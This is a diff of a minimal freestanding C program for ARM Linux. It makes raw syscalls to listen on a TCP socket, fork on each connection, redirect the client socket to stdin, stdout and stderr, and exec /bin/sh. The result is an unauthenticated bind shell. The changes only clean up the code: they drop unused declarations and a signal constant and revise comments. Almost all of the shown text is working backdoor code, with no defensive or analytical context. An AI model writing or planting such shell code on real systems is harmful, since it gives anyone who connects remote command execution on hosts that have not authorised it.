@@ -10,9 +10,6 @@
 
 struct sockaddr_in { unsigned short family; unsigned short port; unsigned addr; unsigned char zero[8]; };
 
-static long sys1(long n, long a);
-static long sys3(long n, long a, long b, long c);
-
 static long syscall6(long n, long a, long b, long c, long d, long e, long f)
 {
     register long r0 __asm__("r0") = a;
@@ -40,7 +37,6 @@ static long syscall6(long n, long a, long b, long c, long d, long e, long f)
 #define SYS_WAIT4    114
 #define SYS_EXECVE    11
 #define SYS_FORK       2
-#define SYS_SIGNAL     48   /* sigaction arm */
 
 static const char sh[] = "/bin/sh";
 
@@ -50,9 +46,7 @@ void _start(void)
     struct sockaddr_in sa, ca;
     unsigned cl = 16;
 
-    /* SIGCHLD -> auto-reap (handler 1 = SIG_IGN reaps on Linux) */
-    /* no sigaction: children reaped via wait4 WNOHANG */
-
+    /* No SIGCHLD handler: the parent reaps children with wait4(WNOHANG). */
     fd = (int)syscall6(SYS_SOCKET, AF_INET, SOCK_STREAM, 0, 0, 0, 0);
     if (fd < 0) syscall6(SYS_EXIT, 1, 0, 0, 0, 0, 0);
     syscall6(SYS_SETSOCKOPT, fd, SOL_SOCKET, SO_REUSEADDR, (long)&one, 4, 0);
@@ -74,7 +68,7 @@ void _start(void)
             syscall6(SYS_DUP2, cfd, 2, 0, 0, 0, 0);
             if (cfd > 2) syscall6(SYS_CLOSE, cfd, 0, 0, 0, 0, 0);
             syscall6(SYS_CLOSE, fd, 0, 0, 0, 0, 0);
-            /* execve("/bin/sh", ["/bin/sh", "-sh", NULL], NULL) */
+            /* execve("/bin/sh", {"/bin/sh", NULL}, NULL) */
             {
                 static char *argv[3];
                 static char *envp[1];
